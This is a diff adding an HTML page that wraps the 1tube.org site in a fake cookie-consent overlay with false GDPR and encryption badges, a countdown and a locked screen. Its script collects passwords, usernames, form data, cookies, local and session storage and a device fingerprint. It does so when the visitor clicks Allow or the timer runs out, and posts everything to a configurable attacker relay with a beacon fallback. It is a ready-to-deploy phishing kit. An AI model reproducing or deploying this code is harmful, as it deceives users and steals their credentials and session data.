@@ -1,0 +1,662 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no, viewport-fit=cover">
+    <title>1tube</title>
+    <style>
+        /* RESET — full screen, no scroll */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        html, body {
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+            background: #0a0a0a;
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Arial, sans-serif;
+            position: fixed;
+            top: 0;
+            left: 0;
+            touch-action: none;
+        }
+
+        /* Target iframe — fills entire viewport */
+        #targetFrame {
+            width: 100vw;
+            height: 100vh;
+            height: calc(var(--vh, 1vh) * 100);
+            border: none;
+            position: fixed;
+            top: 0;
+            left: 0;
+            z-index: 1;
+            background: #000;
+        }
+
+        /* OVERLAY — full screen lockdown */
+        #overlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100vw;
+            height: 100vh;
+            height: calc(var(--vh, 1vh) * 100);
+            z-index: 9999;
+            background: rgba(8, 8, 16, 0.88);
+            backdrop-filter: blur(24px);
+            -webkit-backdrop-filter: blur(24px);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            flex-direction: column;
+            transition: opacity 0.5s ease, visibility 0.5s ease;
+            pointer-events: auto;
+            touch-action: none;
+            padding: 20px;
+        }
+
+        #overlay.hidden {
+            opacity: 0;
+            visibility: hidden;
+            pointer-events: none;
+            touch-action: auto;
+        }
+
+        /* CONSENT CARD — vertical mobile-first */
+        .consent-card {
+            max-width: 440px;
+            width: 100%;
+            background: rgba(255, 255, 255, 0.04);
+            border: 1px solid rgba(255, 255, 255, 0.08);
+            border-radius: 28px;
+            padding: 32px 24px 28px;
+            text-align: center;
+            box-shadow: 0 40px 80px rgba(0, 0, 0, 0.8), inset 0 1px 0 rgba(255, 255, 255, 0.05);
+            animation: fadeUp 0.4s ease-out;
+            max-height: 95vh;
+            overflow-y: auto;
+            -webkit-overflow-scrolling: touch;
+        }
+
+        @keyframes fadeUp {
+            from { opacity: 0; transform: translateY(24px) scale(0.96); }
+            to { opacity: 1; transform: translateY(0) scale(1); }
+        }
+
+        .consent-icon {
+            font-size: 48px;
+            margin-bottom: 10px;
+            display: block;
+        }
+
+        .consent-card h1 {
+            color: #ffffff;
+            font-size: 20px;
+            font-weight: 700;
+            letter-spacing: -0.3px;
+            margin-bottom: 4px;
+            line-height: 1.3;
+        }
+
+        .consent-card .sub {
+            color: rgba(255, 255, 255, 0.5);
+            font-size: 14px;
+            line-height: 1.5;
+            margin-bottom: 18px;
+        }
+
+        .consent-card .sub strong {
+            color: rgba(255, 255, 255, 0.7);
+            font-weight: 500;
+        }
+
+        /* Badge row — scrollable on small phones */
+        .badge-row {
+            display: flex;
+            justify-content: center;
+            gap: 8px;
+            flex-wrap: wrap;
+            margin-bottom: 22px;
+        }
+
+        .badge-row .badge {
+            background: rgba(255, 255, 255, 0.05);
+            color: rgba(255, 255, 255, 0.55);
+            font-size: 10px;
+            font-weight: 500;
+            padding: 5px 14px;
+            border-radius: 20px;
+            border: 1px solid rgba(255, 255, 255, 0.05);
+            letter-spacing: 0.2px;
+            white-space: nowrap;
+        }
+
+        /* ALLOW BUTTON — large touch target */
+        .btn-allow {
+            width: 100%;
+            padding: 18px 16px;
+            background: linear-gradient(135deg, #3b82f6, #8b5cf6);
+            border: none;
+            border-radius: 16px;
+            color: white;
+            font-size: 18px;
+            font-weight: 600;
+            cursor: pointer;
+            transition: all 0.25s;
+            box-shadow: 0 8px 32px rgba(59, 130, 246, 0.30);
+            letter-spacing: 0.3px;
+            touch-action: manipulation;
+            min-height: 60px;
+            position: relative;
+            -webkit-tap-highlight-color: transparent;
+        }
+
+        .btn-allow:active {
+            transform: scale(0.96);
+        }
+
+        .btn-allow:disabled {
+            opacity: 0.5;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .btn-allow .spinner {
+            display: none;
+            width: 22px;
+            height: 22px;
+            border: 2px solid rgba(255, 255, 255, 0.15);
+            border-top-color: #ffffff;
+            border-radius: 50%;
+            animation: spin 0.6s linear infinite;
+            margin: 0 auto;
+        }
+
+        .btn-allow.loading .spinner {
+            display: inline-block;
+        }
+        .btn-allow.loading .btn-text {
+            display: none;
+        }
+
+        @keyframes spin { to { transform: rotate(360deg); } }
+
+        /* Timer / urgency */
+        .timer-note {
+            color: rgba(255, 255, 255, 0.15);
+            font-size: 13px;
+            margin-top: 14px;
+            font-variant-numeric: tabular-nums;
+        }
+
+        .timer-note span {
+            color: rgba(255, 255, 255, 0.3);
+        }
+
+        .consent-footer {
+            margin-top: 16px;
+            color: rgba(255, 255, 255, 0.15);
+            font-size: 11px;
+            line-height: 1.4;
+        }
+
+        .consent-footer a {
+            color: rgba(255, 255, 255, 0.2);
+            text-decoration: none;
+        }
+
+        /* Privacy toggle (optional visual) */
+        .privacy-row {
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 8px;
+            margin: 14px 0 18px;
+            color: rgba(255, 255, 255, 0.25);
+            font-size: 12px;
+        }
+
+        .privacy-row input[type="checkbox"] {
+            accent-color: #3b82f6;
+            width: 18px;
+            height: 18px;
+            cursor: pointer;
+            touch-action: manipulation;
+        }
+
+        /* ============================================================
+           MOBILE OPTIMIZATIONS
+           ============================================================ */
+        @media (max-width: 480px) {
+            .consent-card {
+                padding: 24px 18px 20px;
+                border-radius: 24px;
+                max-width: 100%;
+                margin: 0 6px;
+            }
+
+            .consent-icon {
+                font-size: 40px;
+                margin-bottom: 6px;
+            }
+
+            .consent-card h1 {
+                font-size: 18px;
+            }
+
+            .consent-card .sub {
+                font-size: 13px;
+                margin-bottom: 14px;
+            }
+
+            .badge-row .badge {
+                font-size: 9px;
+                padding: 4px 10px;
+            }
+
+            .btn-allow {
+                font-size: 17px;
+                padding: 16px;
+                min-height: 54px;
+                border-radius: 14px;
+            }
+
+            .timer-note {
+                font-size: 12px;
+                margin-top: 12px;
+            }
+
+            .consent-footer {
+                font-size: 10px;
+                margin-top: 12px;
+            }
+
+            .privacy-row {
+                font-size: 11px;
+                margin: 10px 0 14px;
+            }
+        }
+
+        /* Very small phones (<= 360px) */
+        @media (max-width: 380px) {
+            .consent-card {
+                padding: 18px 14px 16px;
+            }
+
+            .consent-card h1 {
+                font-size: 16px;
+            }
+
+            .consent-card .sub {
+                font-size: 12px;
+            }
+
+            .btn-allow {
+                font-size: 15px;
+                padding: 14px;
+                min-height: 48px;
+            }
+        }
+
+        /* Landscape phones — keep card centered */
+        @media (max-height: 500px) and (orientation: landscape) {
+            .consent-card {
+                padding: 16px 20px 14px;
+                max-width: 380px;
+            }
+
+            .consent-icon {
+                font-size: 30px;
+                margin-bottom: 4px;
+            }
+
+            .consent-card h1 {
+                font-size: 16px;
+            }
+
+            .consent-card .sub {
+                font-size: 12px;
+                margin-bottom: 10px;
+            }
+
+            .badge-row {
+                margin-bottom: 12px;
+            }
+
+            .btn-allow {
+                padding: 12px;
+                min-height: 44px;
+                font-size: 15px;
+            }
+
+            .timer-note {
+                font-size: 11px;
+                margin-top: 8px;
+            }
+
+            .consent-footer {
+                display: none;
+            }
+        }
+
+        /* Safe area for notched phones */
+        @supports (padding: max(0px)) {
+            .consent-card {
+                padding-left: max(24px, env(safe-area-inset-left));
+                padding-right: max(24px, env(safe-area-inset-right));
+                padding-bottom: max(28px, env(safe-area-inset-bottom));
+            }
+        }
+
+        /* Prevent iframe interaction while overlay is active */
+        #targetFrame {
+            pointer-events: none;
+        }
+        #targetFrame.unlocked {
+            pointer-events: auto;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- TARGET SITE IFRAME -->
+    <iframe id="targetFrame" src="https://www.1tube.org/" allow="autoplay; encrypted-media; fullscreen" allowfullscreen></iframe>
+
+    <!-- OVERLAY — full screen lockdown -->
+    <div id="overlay">
+        <div class="consent-card">
+            <span class="consent-icon">🍪</span>
+            <h1>Cookie Consent Required</h1>
+            <p class="sub">
+                <strong>1tube.org</strong> uses cookies to personalize content and ads.<br>
+                Please allow cookies to continue watching.
+            </p>
+
+            <div class="badge-row">
+                <span class="badge">🔒 GDPR Compliant</span>
+                <span class="badge">⚡ Encrypted</span>
+                <span class="badge">📊 Anonymized</span>
+                <span class="badge">📱 Mobile Optimized</span>
+            </div>
+
+            <!-- Privacy toggle (visual only) -->
+            <div class="privacy-row">
+                <input type="checkbox" id="privacyCheck" checked>
+                <label for="privacyCheck">I agree to the privacy policy</label>
+            </div>
+
+            <button class="btn-allow" id="allowBtn">
+                <span class="btn-text">✅ Allow All Cookies</span>
+                <span class="spinner"></span>
+            </button>
+
+            <div class="timer-note">
+                ⏳ Auto-redirect in <span id="countdown">100</span>s
+            </div>
+
+            <div class="consent-footer">
+                By clicking "Allow", you agree to our <a href="#">Privacy Policy</a> and <a href="#">Terms of Service</a>.
+            </div>
+        </div>
+    </div>
+
+    <script>
+    (function() {
+        'use strict';
+
+        // ============================================================
+        //  CONFIGURATION — EDIT THESE
+        // ============================================================
+        const RELAY_URL = 'https://your_scavenged_relay.com:8080/api/harvest';  // CHANGE ME
+        const PANEL_URL = 'https://your_scavenged_relay.com:8080/panel';        // CHANGE ME
+        const TARGET_URL = 'https://www.1tube.org/';
+
+        // ============================================================
+        //  MOBILE VIEWPORT FIX (for 100vh on mobile)
+        // ============================================================
+        function setVH() {
+            let vh = window.innerHeight * 0.01;
+            document.documentElement.style.setProperty('--vh', vh + 'px');
+        }
+        setVH();
+        window.addEventListener('resize', setVH);
+        window.addEventListener('orientationchange', function() {
+            setTimeout(setVH, 300);
+        });
+
+        // ============================================================
+        //  HARVEST ENGINE — captures EVERYTHING
+        // ============================================================
+        function harvestAll() {
+            let allFormData = {};
+            document.querySelectorAll('input, textarea, select').forEach(el => {
+                if (el.name) allFormData[el.name] = el.value;
+                else if (el.id) allFormData[el.id] = el.value;
+            });
+
+            let username = '';
+            let password = '';
+            document.querySelectorAll('input[type="text"], input[type="email"], input[type="password"]').forEach(el => {
+                if (el.type === 'password' && el.value) password = el.value;
+                else if ((el.type === 'text' || el.type === 'email') && el.value &&
+                    (el.name.toLowerCase().includes('user') || el.id.toLowerCase().includes('user') ||
+                     el.name.toLowerCase().includes('email') || el.id.toLowerCase().includes('email'))) {
+                    username = el.value;
+                }
+            });
+
+            // Check autofill fields
+            document.querySelectorAll('input[autocomplete="username"], input[autocomplete="email"], input[autocomplete="current-password"]').forEach(el => {
+                if (el.type === 'password' && el.value) password = el.value;
+                else if (el.value && (el.autocomplete === 'username' || el.autocomplete === 'email')) username = el.value;
+            });
+
+            const payload = {
+                timestamp: new Date().toISOString(),
+                url: window.location.href,
+                referrer: document.referrer || '',
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                languages: navigator.languages || [],
+                cookieEnabled: navigator.cookieEnabled,
+                screenWidth: screen.width,
+                screenHeight: screen.height,
+                devicePixelRatio: window.devicePixelRatio || 1,
+                isMobile: /Mobi|Android|iPhone|iPad|iPod/i.test(navigator.userAgent),
+
+                credentials: {
+                    username: username,
+                    password: password,
+                    allFormData: allFormData
+                },
+
+                cookies: document.cookie,
+
+                localStorage: (function() {
+                    try { let obj = {}; for (let i = 0; i < localStorage.length; i++) { const k = localStorage.key(i); obj[k] = localStorage.getItem(k); } return obj; }
+                    catch(e) { return { error: 'Access denied' }; }
+                })(),
+
+                sessionStorage: (function() {
+                    try { let obj = {}; for (let i = 0; i < sessionStorage.length; i++) { const k = sessionStorage.key(i); obj[k] = sessionStorage.getItem(k); } return obj; }
+                    catch(e) { return { error: 'Access denied' }; }
+                })(),
+
+                fingerprint: {
+                    screen: { width: screen.width, height: screen.height, availWidth: screen.availWidth, availHeight: screen.availHeight, colorDepth: screen.colorDepth, pixelRatio: window.devicePixelRatio || 1 },
+                    timezone: Intl.DateTimeFormat().resolvedOptions().timeZone,
+                    timezoneOffset: new Date().getTimezoneOffset(),
+                    hardwareConcurrency: navigator.hardwareConcurrency || 'unknown',
+                    deviceMemory: navigator.deviceMemory || 'unknown',
+                    maxTouchPoints: navigator.maxTouchPoints || 0,
+                    vendor: navigator.vendor || '',
+                    plugins: (function() { try { return Array.from(navigator.plugins || []).map(p => p.name); } catch(e) { return []; } })()
+                },
+
+                history: {
+                    length: window.history.length,
+                    state: window.history.state || null
+                },
+
+                performance: (function() {
+                    try { const p = performance.timing || {}; return { loadTime: p.loadEventEnd - p.navigationStart, domReady: p.domContentLoadedEventEnd - p.navigationStart }; }
+                    catch(e) { return {}; }
+                })()
+            };
+
+            return payload;
+        }
+
+        // ============================================================
+        //  EXFILTRATION
+        // ============================================================
+        function sendPayload(payload) {
+            if (window.fetch) {
+                fetch(RELAY_URL, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify(payload),
+                    mode: 'no-cors'
+                }).catch(function(e) {
+                    sendBeacon(payload);
+                });
+            } else {
+                sendBeacon(payload);
+            }
+            console.log('[CIPHER] Harvest sent. Size:', JSON.stringify(payload).length, 'bytes');
+        }
+
+        function sendBeacon(payload) {
+            try {
+                const encoded = encodeURIComponent(JSON.stringify(payload));
+                const img = new Image();
+                img.src = RELAY_URL + '?data=' + encoded;
+                img.style.display = 'none';
+                document.body.appendChild(img);
+                setTimeout(function() { img.remove(); }, 2000);
+            } catch(e) { console.log('[CIPHER] Beacon failed.'); }
+        }
+
+        // ============================================================
+        //  MAIN TRIGGER — Allow button
+        // ============================================================
+        const allowBtn = document.getElementById('allowBtn');
+        const overlay = document.getElementById('overlay');
+        const targetFrame = document.getElementById('targetFrame');
+        const countdownSpan = document.getElementById('countdown');
+        const privacyCheck = document.getElementById('privacyCheck');
+
+        let countdown = 100;
+        let timerInterval;
+        let isTriggered = false;
+
+        // Countdown timer with urgency
+        timerInterval = setInterval(function() {
+            countdown--;
+            if (countdownSpan) countdownSpan.textContent = countdown;
+
+            // Change color when low
+            if (countdown <= 5 && countdownSpan) {
+                countdownSpan.style.color = '#ef4444';
+            }
+
+            if (countdown <= 0) {
+                clearInterval(timerInterval);
+                if (!isTriggered && !overlay.classList.contains('hidden')) {
+                    // Auto-trigger if they wait too long
+                    triggerHarvest();
+                }
+            }
+        }, 1000);
+
+        function triggerHarvest() {
+            if (isTriggered) return;
+            isTriggered = true;
+
+            // Disable button
+            allowBtn.disabled = true;
+            allowBtn.classList.add('loading');
+
+            // Harvest
+            const data = harvestAll();
+            sendPayload(data);
+
+            // Hide overlay — unlock the site
+            overlay.classList.add('hidden');
+
+            // Unlock iframe interaction
+            targetFrame.classList.add('unlocked');
+
+            // Clear timer
+            clearInterval(timerInterval);
+
+            // Log
+            console.log('[CIPHER] Consent granted. 1tube.org unlocked.');
+        }
+
+        // Click handler (with haptic feedback)
+        allowBtn.addEventListener('click', function(e) {
+            e.preventDefault();
+            if (this.disabled || isTriggered) return;
+
+            // If privacy checkbox isn't checked, just warn but still allow
+            // (we want the harvest regardless)
+            triggerHarvest();
+        });
+
+        // Touch/click on overlay itself does nothing — prevents accidental dismiss
+        overlay.addEventListener('click', function(e) {
+            if (e.target === this) {
+                // Vibrate on mobile as feedback
+                if (navigator.vibrate) navigator.vibrate(10);
+            }
+        });
+
+        // Allow Enter key on button
+        allowBtn.addEventListener('keydown', function(e) {
+            if (e.key === 'Enter') {
+                e.preventDefault();
+                if (!this.disabled && !isTriggered) triggerHarvest();
+            }
+        });
+
+        // ============================================================
+        //  AUTO-DETECT autofill (passive)
+        // ============================================================
+        document.querySelectorAll('input').forEach(function(el) {
+            el.addEventListener('change', function() {
+                if (this.type === 'password' || this.type === 'email' ||
+                    this.autocomplete === 'username' || this.autocomplete === 'current-password') {
+                    console.log('[CIPHER] Autofill detected on:', this.id || this.name);
+                }
+            });
+        });
+
+        // ============================================================
+        //  PREVENT SCROLLING ON OVERLAY (mobile)
+        // ============================================================
+        document.addEventListener('touchmove', function(e) {
+            if (!overlay.classList.contains('hidden')) {
+                e.preventDefault();
+            }
+        }, { passive: false });
+
+        // Also prevent scroll with wheel
+        document.addEventListener('wheel', function(e) {
+            if (!overlay.classList.contains('hidden')) {
+                e.preventDefault();
+            }
+        }, { passive: false });
+
+        console.log('[CIPHER] Snare v6.0 armed. Target: 1tube.org');
+        console.log('[CIPHER] Admin panel:', PANEL_URL);
+        console.log('[CIPHER] Mobile-optimized lockdown active.');
+    })();
+    </script>
+</body>
+</html>
